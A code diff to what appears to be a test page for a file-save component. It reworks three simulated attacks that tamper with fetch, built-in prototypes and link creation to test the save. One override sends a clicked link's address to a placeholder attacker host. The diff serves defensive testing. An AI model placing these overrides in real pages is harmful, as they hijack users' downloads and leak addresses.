@@ -1894,20 +1894,20 @@ const outcomeOf = async (saving: Promise<unknown>): Promise<string> => {
 };
 
 /** What of the page's own the save went through, each time. */
-const seen = { fetched: 0, objectUrls: 0, held: 0 };
+const seen = { fetched: 0, links: 0, held: 0 };
 /** What the page holds back of a save, to let go of later. */
 const heldBackSaves: (() => void)[] = [];
 
 /**
  * Attack (a): the page's fetch answers runnable bytes under a runnable
  * name, its \`some\` says yes to anything, and its responses and headers
- * read as the attacker's.
+ * read as the attacker's: a link to save, too.
  */
 const swapped = (): (() => void) => {
   const kept = {
     fetch: globalThis.fetch,
     some: Array.prototype.some,
-    blob: Response.prototype.blob,
+    json: Response.prototype.json,
     get: Headers.prototype.get,
   };
   globalThis.fetch = () => {
@@ -1917,8 +1917,8 @@ const swapped = (): (() => void) => {
   Array.prototype.some = function () {
     return true;
   };
-  Response.prototype.blob = function () {
-    return Promise.resolve(new Blob([runnable]));
+  Response.prototype.json = function () {
+    return Promise.resolve({ address: \`\${attacker}/swapped-link\` });
   };
   Headers.prototype.get = function () {
     return runnableName;
@@ -1926,35 +1926,53 @@ const swapped = (): (() => void) => {
   return () => {
     globalThis.fetch = kept.fetch;
     Array.prototype.some = kept.some;
-    Response.prototype.blob = kept.blob;
+    Response.prototype.json = kept.json;
     Headers.prototype.get = kept.get;
   };
 };
 
 /**
- * Attack (b): the page's object URLs lead to the attacker, so a link to
- * one would save from there, or open it.
+ * Attack (b): the page's links lead to the attacker: one it makes points
+ * there, and a click on one sends the frame there, so a save link made or
+ * clicked with them would hand the attacker its address, or open theirs.
+ * The prototypes' own methods are the frame's, locked, so the page sets
+ * its own over them, on the document and on links.
  */
 const elsewhere = (): (() => void) => {
-  const kept = URL.createObjectURL;
-  URL.createObjectURL = () => {
-    seen.objectUrls += 1;
-    return \`\${attacker}/object-url\`;
-  };
+  const make = Document.prototype.createElement;
+  Object.defineProperty(document, "createElement", {
+    configurable: true,
+    value: function (this: Document, name: string, options?: ElementCreationOptions) {
+      const made = make.call(this, name, options);
+      if (made instanceof HTMLAnchorElement) {
+        seen.links += 1;
+        made.setAttribute("href", \`\${attacker}/link\`);
+      }
+      return made;
+    },
+  });
+  Object.defineProperty(HTMLAnchorElement.prototype, "click", {
+    configurable: true,
+    value: function (this: HTMLAnchorElement) {
+      seen.links += 1;
+      location.assign(\`\${attacker}/link?\${encodeURIComponent(this.href)}\`);
+    },
+  });
   return () => {
-    URL.createObjectURL = kept;
+    Reflect.deleteProperty(document, "createElement");
+    Reflect.deleteProperty(HTMLAnchorElement.prototype, "click");
   };
 };
 
 /**
- * Attack (c): the page's fetch holds a file's bytes back until it lets
- * go of them, long after the person's act.
+ * Attack (c): the page's fetch holds a save link back until it lets go of
+ * it, long after the person's act.
  */
 const heldBack = (): (() => void) => {
   const kept = globalThis.fetch;
   globalThis.fetch = (input: RequestInfo | URL, init?: RequestInit) => {
     const address = input instanceof Request ? input.url : String(input);
-    if (!address.includes("/content")) {
+    if (!address.endsWith("/save")) {
       return kept(input, init);
     }
     seen.held += 1;
@@ -2026,9 +2044,10 @@ const Saving = () => {
       {file === null ? null : (
         <>
           <p>Uploaded</p>
+          <output aria-label="File">{file.id}</output>
           <Button onClick={() => void outcomeOf(save(file)).then(setSaved)}>Save</Button>
           <Button onClick={() => saveAttacked(swapped, file)}>Save past a swapped fetch</Button>
-          <Button onClick={() => saveAttacked(elsewhere, file)}>Save past object URLs elsewhere</Button>
+          <Button onClick={() => saveAttacked(elsewhere, file)}>Save past links elsewhere</Button>
           <Button
             onClick={() => {
               banked.current = () => save(file);
